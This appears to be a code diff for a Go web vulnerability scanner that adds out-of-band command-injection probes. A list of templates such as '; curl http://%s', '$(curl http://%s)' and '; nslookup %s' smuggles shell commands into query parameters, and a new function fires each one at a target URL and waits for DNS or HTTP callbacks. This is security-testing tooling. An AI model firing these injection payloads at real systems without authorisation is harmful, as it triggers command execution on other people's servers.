@@ -29,6 +29,7 @@ import (
 
 	"github.com/Zer0Daemon/tachyon/internal/engine"
 	"github.com/Zer0Daemon/tachyon/internal/httpx"
+	"github.com/Zer0Daemon/tachyon/internal/oob"
 	"github.com/Zer0Daemon/tachyon/types"
 )
 
@@ -59,6 +60,25 @@ type shellPayload struct {
 var sleepForms = map[string]string{
 	"posix":   "sleep %d",
 	"windows": "ping -n %d 127.0.0.1",
+}
+
+// cmdOOBTemplates are fire-and-forget payloads for out-of-band detection.
+// Each %s is replaced with a minted OOB domain. We run these alongside the
+// timing loop so a scan catches apps that exec shell but suppress timing
+// (e.g. background-queued jobs where the HTTP response returns before the
+// shell child finishes). Mix of POSIX and Windows forms — nslookup exists
+// on both and is the most reliable single-binary exfil for DNS-only OOB.
+var cmdOOBTemplates = []string{
+	"; curl http://%s",
+	" && curl http://%s",
+	" | curl http://%s",
+	"; wget -qO- http://%s",
+	"`curl http://%s`",
+	"$(curl http://%s)",
+	"; nslookup %s",
+	"\n curl http://%s",
+	"& nslookup %s",
+	" && nslookup %s",
 }
 
 // Payload templates. %s is replaced with one of sleepForms, then %d inside
@@ -99,6 +119,12 @@ func (c *CmdInjection) Run(ctx context.Context, client *httpx.Client, ep engine.
 	}
 
 	params := attackParams(base)
+
+	// Fire OOB probes first. These are fire-and-forget — the scanner's
+	// interaction collector correlates any callbacks into OOB-001
+	// findings asynchronously, independent of the timing loop below.
+	c.fireOOB(ctx, client, base, params)
+
 	baseline := c.measureBaseline(ctx, client, ep.URL)
 	if baseline.count < 2 {
 		return nil, nil, nil
@@ -122,6 +148,40 @@ func (c *CmdInjection) Run(ctx context.Context, client *httpx.Client, ep engine.
 		}
 	}
 	return nil, nil, nil
+}
+
+// fireOOB iterates (params × cmdOOBTemplates), mints one OOB payload per
+// combo, and sends a single GET. It does not read or time the response —
+// confirmation arrives asynchronously on the provider's Interactions()
+// channel and is turned into an OOB-001 finding by the scanner.
+func (c *CmdInjection) fireOOB(ctx context.Context, client *httpx.Client, base *url.URL, params []string) {
+	provider := client.OOB()
+	if provider == nil || !provider.Enabled() {
+		return
+	}
+	for _, param := range params {
+		for _, tmpl := range cmdOOBTemplates {
+			if ctx.Err() != nil {
+				return
+			}
+			payload, ok := oob.MintFor(provider, oob.Context{
+				CheckID: "C-002",
+				URL:     base.String(),
+				Method:  "GET",
+				Param:   param,
+			})
+			if !ok {
+				return
+			}
+			injected := fmt.Sprintf(tmpl, payload.Domain)
+			u := *base
+			q := u.Query()
+			q.Set(param, injected)
+			q.Set("_tachyon", randomHex(6))
+			u.RawQuery = q.Encode()
+			_, _ = client.Get(ctx, u.String())
+		}
+	}
 }
 
 // ---------------------------------------------------------------------------
